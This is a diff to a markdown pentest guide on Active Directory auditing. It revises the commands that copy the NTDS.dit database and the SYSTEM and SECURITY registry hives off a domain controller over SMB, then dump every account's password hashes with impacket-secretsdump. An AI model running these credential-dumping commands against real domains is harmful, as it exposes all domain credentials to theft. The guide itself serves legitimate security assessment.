@@ -61,19 +61,14 @@ pingcastle.exe --healthcheck --server <DOMAIN_CONTROLLER_IP> --user <USERNAME> -
 NTDS.dit is a file designed to domain controller replication. It contains all the internal configuration and can be parsed.  
 To create this file you need an administrator/SYSTEM access to domaine controller and a powershell:
 ```
-C:\>ntdsutil
-ntdsutil: activate instance ntds
-ntdsutil: ifm
-ifm: create full c:\pentest
-ifm: quit
-ntdsutil: quit
+ntdsutil "ac i ntds" "ifm" "create full c:\temp\pentest" q q
 ``` 
 Then extract hashes:
 ```
-smbclient -U <USERNAME>%<PASSWORD> \\\\<DC_IP>\\C$ -c 'get "pentest\Active Directory\ntds.dit"'
-smbclient -U <USERNAME>%<PASSWORD> \\\\<DC_IP>\\C$ -c 'get "pentest\registry\SECURITY"'
-smbclient -U <USERNAME>%<PASSWORD> \\\\<DC_IP>\\C$ -c 'get "pentest\registry\SYSTEM"'
-impacket-secretsdump -ntds pentest\\Active\ Directory\\ntds.dit -system pentest\\registry\\SYSTEM LOCAL > hashes.txt
+smbclient -U <USERNAME>%<PASSWORD> \\\\<DC_IP>\\C$ -c 'get "temp\pentest\Active Directory\ntds.dit"'
+smbclient -U <USERNAME>%<PASSWORD> \\\\<DC_IP>\\C$ -c 'get "temp\pentest\registry\SECURITY"'
+smbclient -U <USERNAME>%<PASSWORD> \\\\<DC_IP>\\C$ -c 'get "temp\pentest\registry\SYSTEM"'
+impacket-secretsdump -ntds temp\\pentest\\Active\ Directory\\ntds.dit -system temp\\pentest\\registry\\SYSTEM LOCAL > hashes.txt
 ```
 The tool `BTA` is specifically designed to audit the informations inside the NTDS.dit file:
 ```
